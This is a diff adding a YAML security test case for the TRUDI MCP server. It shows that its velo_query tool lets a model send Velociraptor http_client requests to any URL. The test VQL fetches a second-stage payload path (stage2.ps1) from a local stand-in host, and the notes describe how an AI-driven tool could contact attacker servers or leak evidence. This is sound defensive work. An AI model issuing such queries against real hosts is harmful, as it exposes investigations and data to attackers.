@@ -1,0 +1,127 @@
+# Matrix case P4156-017 (was P4157-005): velo.query runs any VQL on the Velociraptor server
+# with TRUDI's API account (tools/velo.py 486-506), and
+# velo.upload_artifact_yaml registers any artifact under Custom.TRUDI.
+# (465-483). Nothing limits where that VQL sends requests: http_client()
+# goes to the URL the model writes. TRUDI's own live-monitoring demo issues
+# that account with the administrator role
+# (demo/live-monitoring/scripts/velo-server-entrypoint.sh), which may run
+# http_client.
+# No request leaves the container. The `velo` service starts a Velociraptor
+# 0.77.1 server in the container as the demo does (config generate, an API
+# client "trudi-mcp" with role administrator, frontend), and TRUDI is
+# pointed at that API config. The `recorder` service on 127.0.0.1:18080
+# stands in for the host that serves the payload; it logs each request and
+# answers 404. The run has no network.
+case_id: P4156-017
+problem: P4156
+server: trudi
+variant: trudi-88fbca7
+commit: 88fbca78186b6a0ca40423cf5e37a9dc46ae051e
+display: network
+level: mcp
+realism: possible
+realism_ko: "공격 스크립트가 받아 온 2단계 페이로드가 아직 그 주소에 있는지 확인하려는 일은 실제로 있다. 모델은 도구 설명대로 VQL을 쓸 수 있고, 증거에 적힌 주소를 그대로 넣을 수 있다."
+coverage: "partial: velo.query with http_client only; velo.upload_artifact_yaml (an artifact with execve or http_client) is not run; the payload host is a local stand-in on 127.0.0.1"
+coverage_ko: "`velo.query`의 http_client만 보였다. `velo.upload_artifact_yaml`로 명령 실행 아티팩트를 올리는 경로는 돌리지 않았다. 페이로드 호스트는 127.0.0.1의 로컬 대역이다."
+summary: >-
+  velo_query with VQL that calls http_client() on the payload URL from the
+  case (the local stand-in at 127.0.0.1:18080) makes the Velociraptor server
+  send GET /dl/stage2.ps1 to that host, as the recorder logs, and answers
+  success with the 404 response: the model picks the destination and TRUDI
+  does not check it.
+summary_ko: "`velo_query`에 페이로드 주소로 http_client를 부르는 VQL을 넣었더니 Velociraptor 서버가 그 주소로 요청을 보냈다. TRUDI는 목적지를 확인하지 않고 성공으로 답했다."
+symptom_ko: "`velo_query`는 받은 VQL을 TRUDI의 API 계정으로 그대로 실행한다. http_client가 모델이 적은 주소로 GET 요청을 보냈고, 대역 서버에 기록됐다. 응답은 success이고 받은 404 응답을 행으로 돌려준다."
+expected_ko: "외부로 요청을 보내는 VQL 함수는 막거나 허용한 목적지로만 보내야 한다. 보내야 한다면 사람의 승인을 받아야 한다."
+impact_ko: "조사 장비가 공격자 서버에 직접 연결할 수 있다. 공격자는 조사가 시작됐다는 사실과 조사 장비의 주소를 알게 된다. 같은 방법으로 증거나 자격증명이 담긴 요청도 보낼 수 있다."
+setup_ko: "TRUDI 데모처럼 컨테이너 안에 Velociraptor 서버를 띄우고 administrator 역할의 API 계정을 만들었다. 공격 스크립트가 2단계 페이로드를 받아 온 서버는 로컬 대역으로 두었다. 대역은 받은 요청만 기록한다."
+env:
+  TRUDI_VELO_API_CONFIG: ${OUTSIDE}/velo/api.config.yaml
+fixture:
+  - path: analysis/.keep
+    root: db
+    text: ""
+services:
+  - name: velo
+    ready_port: 8001
+    ready_timeout_s: 120
+    args: ["${OUTSIDE}/velo"]
+    text: |
+      #!/usr/bin/env python3
+      # A Velociraptor server as TRUDI's live-monitoring demo sets one up
+      # (demo/live-monitoring/scripts/velo-server-entrypoint.sh): config
+      # generate with a merge, an API client config for "trudi-mcp" with the
+      # role administrator, then the frontend. Everything is bound to
+      # 127.0.0.1 and kept under the given folder.
+      import json, os, subprocess, sys
+      state = sys.argv[1]
+      os.makedirs(state, exist_ok=True)
+      merge = {
+          "Datastore": {"implementation": "FileBaseDataStore", "location": f"{state}/data",
+                        "filestore_directory": f"{state}/data/filestore"},
+          "Frontend": {"bind_address": "127.0.0.1", "bind_port": 8000},
+          "API": {"bind_address": "127.0.0.1", "bind_port": 8001},
+          "GUI": {"bind_address": "127.0.0.1", "bind_port": 8889},
+          "Client": {"server_urls": ["https://127.0.0.1:8000/"]},
+          "Logging": {"output_directory": f"{state}/logs", "separate_logs_per_component": True},
+      }
+      cfg = f"{state}/server.config.yaml"
+      out = subprocess.run(["velociraptor", "config", "generate", "--merge", json.dumps(merge)],
+                           check=True, capture_output=True, text=True).stdout
+      open(cfg, "w").write(out)
+      subprocess.run(["velociraptor", "--config", cfg, "config", "api_client",
+                      "--name", "trudi-mcp", "--role", "administrator", f"{state}/api.config.yaml"],
+                     check=True, capture_output=True)
+      os.execvp("velociraptor", ["velociraptor", "--config", cfg, "frontend"])
+  - name: recorder
+    ready_port: 18080
+    args: ["${OUTSIDE}/received.log"]
+    text: |
+      #!/usr/bin/env python3
+      # Stand-in for the host that served the second-stage payload: logs the
+      # request line and headers of each request on 127.0.0.1:18080 and
+      # answers 404. Nothing is forwarded.
+      import socket, sys, threading
+      log_path = sys.argv[1]
+      lock = threading.Lock()
+      def handle(c):
+          try:
+              f = c.makefile("rb")
+              lines = [f.readline().decode(errors="replace").rstrip()]
+              while True:
+                  ln = f.readline()
+                  if ln in (b"", b"\r\n", b"\n"):
+                      break
+                  lines.append("  " + ln.decode(errors="replace").rstrip())
+              with lock, open(log_path, "a") as lf:
+                  lf.write("\n".join(lines) + "\n")
+              c.sendall(b"HTTP/1.1 404 Not Found\r\nContent-Length: 0\r\nConnection: close\r\n\r\n")
+          finally:
+              c.close()
+      srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+      srv.bind(("127.0.0.1", 18080)); srv.listen(16)
+      while True:
+          c, _ = srv.accept()
+          threading.Thread(target=handle, args=(c,), daemon=True).start()
+steps:
+  - tool: misc_start_execution_log
+    note_ko: "준비: 사건 trace를 연다"
+    args:
+      case_id: P4157-005
+      output_path: ${DB_DIR}/analysis/trace.json
+      case_dir: ${DB_DIR}
+      launch_dashboard: false
+  - tool: velo_query
+    note_ko: "결함 호출: 페이로드 주소로 http_client를 부르는 VQL"
+    timeout_s: 120
+    args:
+      vql: "SELECT Url, Response, Content FROM http_client(url='http://127.0.0.1:18080/dl/stage2.ps1', method='GET')"
+expect:
+  - step: 2
+    note_ko: "요청을 보내고 성공으로 답한다"
+    regex: '"success":\s*true'
+  - step: 2
+    note_ko: "응답 행에 대역 서버의 404가 실린다"
+    regex: '"Url":\s*"http://127\.0\.0\.1:18080/dl/stage2\.ps1",\s*"Response":\s*404'
+  - file_contains: ${OUTSIDE}/received.log
+    note_ko: "Velociraptor 서버가 모델이 정한 주소로 GET 요청을 보냈다"
+    text: "GET /dl/stage2.ps1 HTTP/1.1"
